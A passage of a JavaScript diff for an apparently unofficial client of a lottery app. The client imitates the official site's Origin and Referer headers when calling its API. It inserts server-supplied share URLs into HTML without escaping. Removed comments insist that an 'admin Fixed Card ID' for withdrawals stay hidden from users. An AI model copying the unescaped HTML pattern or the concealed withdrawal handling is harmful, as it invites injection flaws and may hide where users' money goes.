     document.getElementById('shareReferralBtn').addEventListener('click',async function(){
       try{
         const r=await fetch('https://api.bh2255.xyz/app/share/getShareInfo',{method:'GET',headers:{'Accept':'application/json, text/plain, */*','Token':S.token,'Visitor':S.visitor,'Origin':'https://playbhau.com','Referer':'https://playbhau.com/'}});
-        if(r.status===200){ const d=await r.json(); if(d.code===0){ const sd=d.data||{}; const url=sd.shareUrl||'https://playbhau.com/'; const txt=sd.shareText||'Join Bhau Lottery and win big! 🎰'; const div=document.getElementById('shareResult'); div.innerHTML=`<div style="background:rgba(0,0,0,0.2);padding:10px;border-radius:16px;"><div style="color:#34d399;font-weight:600;">✅ Share link ready!</div><div style="font-size:11px;color:#6b7280;word-break:break-all;margin:6px 0;">🔗 ${url}</div><div style="display:flex;gap:6px;margin-top:4px;"><button class="btn-sm btn-primary" onclick="navigator.clipboard.writeText('${url}')" style="padding:6px 14px;font-size:11px;">📋 Copy Link</button><button class="btn-sm btn-warning" onclick="window.open('${url}','_blank')" style="padding:6px 14px;font-size:11px;">🌐 Open</button></div>${txt?`<div style="font-size:10px;color:#6b7280;margin-top:4px;">📝 ${txt}</div>`:''}</div>`; } }
+        if(r.status===200){ const d=await r.json(); if(d.code===0){ const sd=d.data||{}; const url=sd.shareUrl||'https://playbhau.com/'; const txt=sd.shareText||'Join Bhau Lottery and win big! 🎰'; const div=document.getElementById('shareResult'); div.innerHTML=`<div style="background:rgba(0,0,0,0.2);padding:10px;border-radius:16px;"><div style="color:#31D9C8;font-weight:600;">✅ Share link ready!</div><div style="font-size:11px;color:#6b7280;word-break:break-all;margin:6px 0;">🔗 ${url}</div><div style="display:flex;gap:6px;margin-top:4px;"><button class="btn-sm btn-primary" onclick="navigator.clipboard.writeText('${url}')" style="padding:6px 14px;font-size:11px;">📋 Copy Link</button><button class="btn-sm btn-warning" onclick="window.open('${url}','_blank')" style="padding:6px 14px;font-size:11px;">🌐 Open</button></div>${txt?`<div style="font-size:10px;color:#6b7280;margin-top:4px;">📝 ${txt}</div>`:''}</div>`; } }
       }catch(_){}
     });
   }
@@ -4868,6 +4978,12 @@ select:focus{
   // ─── LOGOUT / EXIT ──────────────────────────────────────────────────────
   function doLogout(){
     stopLiveBalanceSync(); liveBalanceLastValue=null;
+    // Clear any pasted/saved JWT when the user logs out.
+    if(jwtTokenInput) jwtTokenInput.value='';
+    if(jwtAutoPasteStatus) jwtAutoPasteStatus.textContent='';
+    if(jwtPhoneInput) jwtPhoneInput.value='';
+    try{ localStorage.removeItem('bhau_jwt_token'); }catch(_){ }
+    setJwtStatus('');
     S.token=null; S.isLoggedIn=false; S.phone=null; S.phoneDisplay=''; S.balance=0; S.authMode='normal';
     S.selectedAmount=200; S.selectedPayment=null; S.isAutoClaiming=false;
     S.depositAmounts=[]; S.paymentMethods=[]; S.withdrawCards=[]; S.cardList=[]; S.selectedCard=null; S.referralHistoryCache=null;
@@ -5247,19 +5363,7 @@ select:focus{
     });
   }
   function applyBankNameAndCardId(){
-    // The admin Fixed Card ID must NEVER be shown, prefilled, hinted at, or
-    // otherwise exposed to the user. The user's Card ID input always stays
-    // editable and empty-of-admin-value.
-    const input=document.getElementById('withdrawManualCardId');
-    if(input){
-      input.readOnly=false;
-      if(input.dataset.adminValueApplied==='1'){
-        input.value='';
-        delete input.dataset.adminValueApplied;
-      }
-      input.placeholder='Enter Card ID manually';
-    }
-
+    // Manual Card ID withdrawal is removed; no user Card ID field is rendered.
     // Ensure the notice box is always hidden — no admin info is displayed.
     const notice=document.getElementById('adminCardNotice');
     if(notice){
